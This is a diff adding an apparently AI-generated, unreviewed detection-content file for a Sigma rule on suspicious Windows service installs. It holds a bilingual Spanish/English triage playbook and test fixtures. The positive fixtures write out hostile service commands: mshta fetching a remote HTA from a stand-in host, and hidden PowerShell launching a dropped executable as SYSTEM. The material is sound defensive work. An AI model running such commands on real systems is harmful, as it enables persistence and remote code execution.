@@ -1,0 +1,135 @@
+{
+  "rule": {
+    "id": "70f00d10-60b2-4f34-b9a0-dc3df3fe762a",
+    "title": "Suspicious Service Installation Script",
+    "level": "high",
+    "status": "test",
+    "author": "pH-T (Nextron Systems)",
+    "path": "windows/builtin/system/service_control_manager/win_system_susp_service_installation_script.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/builtin/system/service_control_manager/win_system_susp_service_installation_script.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1543.003"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Se instaló un servicio de Windows cuyo ImagePath inicia un intérprete de scripts o un LOLBin (PowerShell, mshta, rundll32, etc.) con un flag de comando en línea como -c, -r o -k. Este tipo de servicio se usa con frecuencia para ejecutar comandos del atacante como SYSTEM.",
+      "what_it_detects": "Evento 7045 del log System, con proveedor Service Control Manager, donde ImagePath contiene cscript, mshta, powershell, pwsh, regsvr32, rundll32 o wscript, además de ' -c ', ' -r ' o ' -k ' (incluye variantes de guion como '/c').",
+      "why_it_matters": "Crear un servicio de Windows (ATT&CK T1543.003) da persistencia y ejecución con privilegios SYSTEM. Las herramientas de ejecución remota y movimiento lateral suelen instalar servicios temporales que ejecutan comandos de script de una línea.",
+      "triage_steps": [
+        "Revise ImagePath completo, ServiceName, StartType y AccountName del evento 7045. Busque comandos codificados, descargas, URLs o rutas temporales.",
+        "Verifique si ServiceName parece aleatorio o imita un servicio legítimo. Compruebe si se creó el mismo servicio en otros hosts.",
+        "En el mismo host, +/- 15 minutos, busque logons (4624 tipo 3), eventos 4697, acceso SMB o ADMIN$ y la IP de origen.",
+        "Revise la telemetría de procesos: procesos hijos de services.exe que coincidan con ImagePath, sus conexiones de red, archivos creados y procesos hijos.",
+        "Identifique la cuenta que instaló el servicio y confirme si administra este host de forma habitual.",
+        "Busque alertas previas del mismo host, usuario e IP de origen, y el mismo ImagePath en toda la flota."
+      ],
+      "false_positives": [
+        "La regla no indica falsos positivos conocidos. Scripts administrativos o de despliegue poco comunes podrían instalar servicios que ejecutan PowerShell con -c o rundll32.",
+        "Algunos instaladores de software heredado o agentes de monitoreo encapsulan scripts en servicios. Valide el servicio con el responsable del sistema y los registros de cambios."
+      ],
+      "response_steps": [
+        "Confirme con el responsable del host y los registros de cambios si el servicio está autorizado. Preserve el evento, el ImagePath y los artefactos relacionados.",
+        "Si es malicioso, aísle el host y deshabilite la cuenta comprometida o restablezca sus credenciales.",
+        "Detenga y elimine el servicio solo después de documentar su configuración. Elimine los payloads y otras persistencias que haya creado.",
+        "Determine el alcance del movimiento lateral desde el host y la cuenta de origen. Luego restaure los sistemas y vigile si el servicio reaparece."
+      ],
+      "severity_rationale": "Los servicios legítimos rara vez ejecutan intérpretes de scripts con flags de comando en línea, por lo que este patrón indica con fuerza persistencia o ejecución remota como SYSTEM y justifica la severidad alta."
+    },
+    "en": {
+      "summary": "A new Windows service was installed whose ImagePath starts a script interpreter or LOLBin (PowerShell, mshta, rundll32, etc.) with an inline command flag such as -c, -r or -k. Services like this are often used to run attacker commands as SYSTEM.",
+      "what_it_detects": "System log Event ID 7045 from Service Control Manager where ImagePath contains cscript, mshta, powershell, pwsh, regsvr32, rundll32 or wscript, plus ' -c ', ' -r ' or ' -k ' (dash variants such as '/c' included).",
+      "why_it_matters": "Creating a Windows service (ATT&CK T1543.003) gives persistence and SYSTEM-level execution. Remote execution tools and lateral movement frameworks often install short-lived services that run one-line script commands.",
+      "triage_steps": [
+        "Read the full ImagePath, ServiceName, StartType and AccountName from the 7045 event. Look for encoded commands, download cradles, URLs or temp-folder paths.",
+        "Check whether ServiceName looks random or imitates a legitimate service. Check whether the same service was created on other hosts.",
+        "On the same host within +/- 15 minutes, look for logons (4624 type 3), 4697 events, SMB or ADMIN$ access and the source IP that started them.",
+        "Review process telemetry for services.exe child processes that match the ImagePath. Follow their network connections, created files and child processes.",
+        "Identify the account that installed the service and check whether it normally administers this host.",
+        "Search for earlier alerts on the same host, user and source IP, and for the same ImagePath across the fleet."
+      ],
+      "false_positives": [
+        "The rule lists no known false positives. Unusual admin or deployment scripts might install services that run PowerShell with -c or rundll32.",
+        "Some legacy software installers or monitoring agents wrap scripts in services. Confirm the service with the system owner and the change records."
+      ],
+      "response_steps": [
+        "Confirm with the host owner and the change records whether the service is authorized. Keep the event, the ImagePath and any related artifacts.",
+        "If it is malicious, isolate the host and disable the compromised account or reset its credentials.",
+        "Stop and delete the service only after you capture its configuration. Remove the payloads and other persistence it created.",
+        "Scope lateral movement from the source host and account. Then restore the systems and watch for the service coming back."
+      ],
+      "severity_rationale": "Legitimate services rarely run script interpreters with inline command flags, so this pattern strongly suggests SYSTEM-level persistence or remote execution and fits high severity."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Service runs cmd /c (windash variant of -c) that launches mshta against a remote HTA",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "WS-0142.andes.example.com",
+          "ServiceName": "xKq7Tm2",
+          "ImagePath": "%COMSPEC% /c mshta.exe http://update.example.com/svc.hta",
+          "ServiceType": "user mode service",
+          "StartType": "demand start",
+          "AccountName": "LocalSystem"
+        }
+      },
+      {
+        "description": "Service directly runs hidden PowerShell with an inline -c command",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "SRV-FILE01.andes.example.com",
+          "ServiceName": "WinUpdateHelper",
+          "ImagePath": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -nop -w hidden -c \"Start-Process C:\\Users\\Public\\upd.exe\"",
+          "ServiceType": "user mode service",
+          "StartType": "auto start",
+          "AccountName": "LocalSystem"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Legitimate svchost service group with -k but no script interpreter or LOLBin",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "WS-0142.andes.example.com",
+          "ServiceName": "VendorSyncSvc",
+          "ImagePath": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p",
+          "ServiceType": "user mode service",
+          "StartType": "auto start",
+          "AccountName": "LocalSystem"
+        }
+      },
+      {
+        "description": "Vendor agent whose path contains 'pwsh' but uses no -c, -r or -k flag",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "SRV-APP02.andes.example.com",
+          "ServiceName": "PwshAgent",
+          "ImagePath": "\"C:\\Program Files\\Example\\pwshagent.exe\" --service",
+          "ServiceType": "user mode service",
+          "StartType": "auto start",
+          "AccountName": "LocalSystem"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:09+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
